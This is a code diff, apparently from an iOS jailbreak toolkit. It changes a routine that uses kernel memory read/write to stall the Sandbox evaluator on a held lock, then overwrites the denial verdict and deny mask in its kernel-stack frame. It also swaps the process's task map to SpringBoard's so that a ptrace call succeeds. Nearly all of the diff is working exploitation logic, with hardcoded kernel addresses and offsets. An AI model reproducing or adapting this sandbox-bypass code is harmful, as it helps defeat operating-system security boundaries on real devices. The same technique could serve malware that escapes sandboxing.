@@ -1563,14 +1563,28 @@ typedef struct {
     uint64_t lockAddr;
     uint64_t msgAddr;
     uint64_t slide;
+    volatile int ready;
+    volatile int go;
     volatile int finished;
     volatile int patched;
+    volatile unsigned attempts;
+    volatile int hitWhich;
+    volatile uint64_t hitLrRaw;
+    volatile uint64_t hitSlot;
+    volatile uint64_t hitKsp;
+    volatile uint64_t hitResBefore;
+    volatile uint64_t hitResAfter;
+    volatile uint64_t hitArgs;
+    volatile uint64_t hitDenyBefore;
+    volatile uint64_t hitDenyAfter;
+    volatile int hitWroteRes;
+    volatile int hitWroteDeny;
 } EPSelfStackCtx;
 
-/* Park our thread inside the Sandbox evaluator's reporting path (by holding
- * the sandbox duplicate-report lock) and zero the denial verdict word at
- * caller_sp+0x18 (saved-LR slot + 0x20) plus the args deny mask (+0xa0). The
- * same stack geometry was proven for the sandbox mach-trap filter path. */
+/* Runs on a thread created before the task->map swap (so its thread->map is
+ * our own map). Waits for the main thread to park inside the Sandbox
+ * evaluator reporting lock, finds the evaluator frame on the main thread's
+ * kernel stack, zeroes its denial verdict, then releases the lock. */
 static void *EPSelfStackHelper(void *arg) {
     EPSelfStackCtx *ctx = (EPSelfStackCtx *)arg;
     TCKernel *kernel = TCKernel.shared;
@@ -1580,14 +1594,16 @@ static void *EPSelfStackHelper(void *arg) {
         0xfffffe000a86689cULL + ctx->slide,
         0xfffffe000a86fdf4ULL + ctx->slide
     };
+    uint8_t *buf = malloc(0x4000);
+    ctx->ready = 1;
+    while (!ctx->go && !ctx->finished) usleep(1000);
     BOOL patched = NO;
     unsigned attempts = 0;
-    uint8_t *buf = malloc(0x4000);
-    if (buf) {
-        for (int attempt = 0; attempt < 1200 && !patched && !ctx->finished;
+    if (buf && !ctx->finished) {
+        for (int attempt = 0; attempt < 1500 && !patched && !ctx->finished;
              ++attempt) {
             attempts++;
-            usleep(2000);
+            usleep(1000);
             uint64_t ksRaw = 0, kspRaw = 0;
             if (!EPRead(kernel, ctx->targetThread + 0x150, &ksRaw, 8)) continue;
             uint64_t kstack = EPNormalizePointer(ksRaw);
@@ -1628,7 +1644,7 @@ static void *EPSelfStackHelper(void *arg) {
             if (!slot) continue;
             uint64_t lr1 = 0, lr2 = 0, kspRaw2 = 0;
             (void)EPRead(kernel, slot, &lr1, 8);
-            usleep(10000);
+            usleep(8000);
             (void)EPRead(kernel, kstack + 0x60, &kspRaw2, 8);
             (void)EPRead(kernel, slot, &lr2, 8);
             if (lr1 != lr2 || EPNormalizePointer(kspRaw2) != ksp) continue;
@@ -1657,34 +1673,28 @@ static void *EPSelfStackHelper(void *arg) {
             }
             patched = YES;
             ctx->patched = 1;
-            TCTweakCoreWatcherLog([NSString stringWithFormat:
-                @"EPSELF hit attempt=%u idx=%d lrRaw=0x%llx slot=0x%llx "
-                @"ksp=0x%llx resBefore=0x%llx resAfter=0x%llx wroteRes=%d "
-                @"args=0x%llx denyBefore=0x%llx denyAfter=0x%llx wroteDeny=%d",
-                attempts, which, (unsigned long long)lrRaw,
-                (unsigned long long)slot, (unsigned long long)ksp,
-                (unsigned long long)resBefore, (unsigned long long)resAfter,
-                wroteRes, (unsigned long long)argsPtr,
-                (unsigned long long)denyBefore,
-                (unsigned long long)denyAfter, wroteDeny]);
+            ctx->hitWhich = which;
+            ctx->hitLrRaw = lrRaw;
+            ctx->hitSlot = slot;
+            ctx->hitKsp = ksp;
+            ctx->hitResBefore = resBefore;
+            ctx->hitResAfter = resAfter;
+            ctx->hitArgs = argsPtr;
+            ctx->hitDenyBefore = denyBefore;
+            ctx->hitDenyAfter = denyAfter;
+            ctx->hitWroteRes = wroteRes ? 1 : 0;
+            ctx->hitWroteDeny = wroteDeny ? 1 : 0;
         }
     }
     if (buf) free(buf);
-    if (!patched) {
-        TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"EPSELF nohit attempts=%u finished=%d",
-            attempts, ctx->finished]);
-    }
+    ctx->attempts = attempts;
+    /* Release the reporting lock so our parked syscall can continue. */
     {
         uint64_t zero = 0;
         (void)[kernel writeBuffer:ctx->msgAddr input:&zero size:8];
         uint32_t lw = [kernel read32OrZero:ctx->lockAddr + 8];
         uint32_t cleared = lw & ~0x10000u;
         (void)[kernel writeBuffer:ctx->lockAddr + 8 input:&cleared size:4];
-        uint32_t back = [kernel read32OrZero:ctx->lockAddr + 8];
-        TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"EPSELF unlock lw=0x%x -> 0x%x back=0x%x patched=%d",
-            lw, cleared, back, patched]);
     }
     return NULL;
 }
@@ -1764,31 +1774,11 @@ BOOL TCExecSelfTraceAttachProbe(NSString **summary, NSError **error) {
         if (error) *error = EPError(206, @"self kernel thread not resolved");
         return NO;
     }
-
-    uint64_t zero = 0;
-    BOOL sw = [kernel writeBuffer:selfTask + EPTaskMapOffset
-                            input:&sbMap size:8];
-    uint64_t mapBack = 0;
-    (void)EPRead(kernel, selfTask + EPTaskMapOffset, &mapBack, 8);
-    sw = sw && mapBack == sbMap;
-    if (!sw) {
-        (void)[kernel writeBuffer:selfTask + EPTaskMapOffset
-                            input:&selfMap size:8];
-        if (error) *error = EPError(207, @"task->map swap failed");
-        return NO;
-    }
     uint64_t lockAddr = 0xfffffe000b855000ULL + kernel.kernelSlide;
     uint64_t msgAddr = lockAddr + 0x20;
-    uint32_t lw = [kernel read32OrZero:lockAddr + 8];
-    uint32_t nw = lw | 0x00410000u;
-    (void)[kernel writeBuffer:msgAddr input:&zero size:8];
-    BOOL lwrote = [kernel writeBuffer:lockAddr + 8 input:&nw size:4];
-    uint32_t lback = [kernel read32OrZero:lockAddr + 8];
-    TCTweakCoreWatcherLog([NSString stringWithFormat:
-        @"EPSELF lock addr=0x%llx msg=0x%llx lw=0x%x nw=0x%x wrote=%d back=0x%x",
-        (unsigned long long)lockAddr, (unsigned long long)msgAddr,
-        lw, nw, lwrote, lback]);
 
+    /* The helper must be created before task->map is redirected, so its
+     * thread->map is our own address space. */
     EPSelfStackCtx ctx;
     memset(&ctx, 0, sizeof(ctx));
     ctx.targetThread = myThr;
@@ -1798,15 +1788,32 @@ BOOL TCExecSelfTraceAttachProbe(NSString **summary, NSError **error) {
     pthread_t helper;
     int pr = pthread_create(&helper, NULL, EPSelfStackHelper, &ctx);
     if (pr != 0) {
-        (void)[kernel writeBuffer:lockAddr + 8 input:&lw size:4];
-        (void)[kernel writeBuffer:selfTask + EPTaskMapOffset
-                            input:&selfMap size:8];
         if (error) *error = EPError(208, @"helper pthread_create failed");
         return NO;
     }
-    usleep(15000);
+    for (int i = 0; i < 2000 && !ctx.ready; ++i) usleep(1000);
+    if (!ctx.ready) {
+        ctx.finished = 1;
+        pthread_join(helper, NULL);
+        if (error) *error = EPError(208, @"helper did not start");
+        return NO;
+    }
+
+    uint64_t zero = 0;
+    uint32_t lw = [kernel read32OrZero:lockAddr + 8];
+    uint32_t nw = lw | 0x00410000u;
+    (void)[kernel writeBuffer:msgAddr input:&zero size:8];
+    BOOL lwrote = [kernel writeBuffer:lockAddr + 8 input:&nw size:4];
+    uint32_t lback = [kernel read32OrZero:lockAddr + 8];
     uint32_t lfBefore = [kernel read32OrZero:selfProc + lflagOff];
-    EPMsgbuf mbPre = EPMsgbufSnapshot(kernel);
+    /* Arm the helper before touching task->map (all threads it creates now
+     * inherit our own map through thread->map). */
+    ctx.go = 1;
+    for (volatile int spin = 0; spin < 500000; ++spin) { }
+    /* The map swap is the last KRW operation before the syscall: no
+     * filesystem or KRW round-trips run while task->map is SpringBoard's. */
+    BOOL sw = [kernel writeBuffer:selfTask + EPTaskMapOffset
+                            input:&sbMap size:8];
     errno = 0;
     int tr = ptrace(0 /* PT_TRACE_ME */, 0, NULL, 0);
     int te = errno;
@@ -1817,7 +1824,6 @@ BOOL TCExecSelfTraceAttachProbe(NSString **summary, NSError **error) {
     rw = rw && mapAfter == selfMap;
     ctx.finished = 1;
     pthread_join(helper, NULL);
-    EPLogMsgbufDelta(kernel, mbPre, @"EPSELF_PTRACE");
     uint64_t allows = 0;
     BOOL allowsOK = EPReadProcTXMAllows(kernel, sbProc, &allows);
     uint32_t lfNow = [kernel read32OrZero:selfProc + lflagOff];
@@ -1827,9 +1833,22 @@ BOOL TCExecSelfTraceAttachProbe(NSString **summary, NSError **error) {
         (void)[kernel writeBuffer:selfProc + lflagOff input:&lfClear size:4];
     uint32_t lfFinal = [kernel read32OrZero:selfProc + lflagOff];
     TCTweakCoreWatcherLog([NSString stringWithFormat:
-        @"EPSELF done ptrace=%d errno=%d patched=%d lfBefore=0x%x lfNow=0x%x "
-        @"lfFinal=0x%x mapRestored=%d sbAllows=0x%llx bit0=%llu",
-        tr, te, ctx.patched, lfBefore, lfNow, lfFinal, rw,
+        @"EPSELF lock lw=0x%x nw=0x%x wrote=%d back=0x%x swap=%d", lw, nw,
+        lwrote, lback, sw]);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPSELF result ptrace=%d errno=%d patched=%d attempts=%u "
+        @"hitIdx=%d lrRaw=0x%llx slot=0x%llx ksp=0x%llx "
+        @"res=0x%llx->0x%llx wroteRes=%d args=0x%llx deny=0x%llx->0x%llx wroteDeny=%d",
+        tr, te, ctx.patched, ctx.attempts, ctx.hitWhich,
+        (unsigned long long)ctx.hitLrRaw, (unsigned long long)ctx.hitSlot,
+        (unsigned long long)ctx.hitKsp, (unsigned long long)ctx.hitResBefore,
+        (unsigned long long)ctx.hitResAfter, ctx.hitWroteRes,
+        (unsigned long long)ctx.hitArgs, (unsigned long long)ctx.hitDenyBefore,
+        (unsigned long long)ctx.hitDenyAfter, ctx.hitWroteDeny]);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPSELF done lfBefore=0x%x lfNow=0x%x lfFinal=0x%x mapRestored=%d "
+        @"sbAllows=0x%llx bit0=%llu",
+        lfBefore, lfNow, lfFinal, rw,
         (unsigned long long)allows, (unsigned long long)(allows & 1)]);
     if (!rw) {
         if (error) *error = EPError(209, @"task->map restore failed");
